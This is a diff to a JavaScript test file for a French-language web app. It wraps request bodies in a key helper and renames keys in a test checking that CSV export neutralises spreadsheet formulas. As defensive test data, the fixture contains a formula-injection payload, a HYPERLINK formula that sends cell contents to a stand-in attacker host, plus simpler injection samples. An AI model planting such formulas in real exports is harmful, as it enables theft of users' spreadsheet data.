@@ -5,7 +5,7 @@ import { createHash, randomBytes, scryptSync } from 'node:crypto';
 import { createApp } from '../src/server.js';
 import { creerComptes } from '../src/seed.js';
 import { hacher, verifier, doitEtreRehache, verifierRegle } from '../src/motdepasse.js';
-import { baseVide, fermerBase } from './helpers.js';
+import { baseVide, fermerBase, avecCle } from './helpers.js';
 
 after(fermerBase);
 const J = { 'Content-Type': 'application/json' };
@@ -24,7 +24,7 @@ async function demarre() {
     return { status: r.status, cookie: brut, jeton: brut.replace('sid=', '') };
   };
   const api = (cookie) => async (path, method = 'GET', body) => {
-    const r = await fetch(base + '/api' + path, { method, headers: { ...J, cookie }, body: body === undefined ? undefined : JSON.stringify(body) });
+    const r = await fetch(base + '/api' + path, { method, headers: { ...J, cookie }, body: body === undefined ? undefined : JSON.stringify(avecCle(body)) });
     const texte = await r.text(); let data = null; try { data = JSON.parse(texte); } catch { data = texte; }
     return { status: r.status, data, headers: r.headers };
   };
@@ -130,8 +130,8 @@ test('export CSV : les formules Excel sont neutralisées, les nombres restent de
     const l = await login('admin@local.test', 'Admin-Mdp-12345'); const A = api(l.cookie);
     await A('/ravitaillements', 'POST', { prestataire_id: prest, quantite: 20, source: 'EXTERNE' });
     await A('/implantations', 'POST', { prestataire_id: prest, quantite: 3, commentaire: '=HYPERLINK("http://evil.example/?x="&A1;"clic")' });
-    await A('/implantations', 'POST', { prestataire_id: prest, quantite: 1, commentaire: '+1+1', cle: 'z' });
-    await A('/implantations', 'POST', { prestataire_id: prest, quantite: 1, commentaire: '@SUM(1)', cle: 'z2' });
+    await A('/implantations', 'POST', { prestataire_id: prest, quantite: 1, commentaire: '+1+1', cle: 'csv-test-z1' });
+    await A('/implantations', 'POST', { prestataire_id: prest, quantite: 1, commentaire: '@SUM(1)', cle: 'csv-test-z2' });
     const csv = await (await fetch(base + '/api/export/historique.csv', { headers: { cookie: l.cookie } })).text();
     assert.doesNotMatch(csv, /"=HYPERLINK/);
     assert.match(csv, /"'=HYPERLINK/);
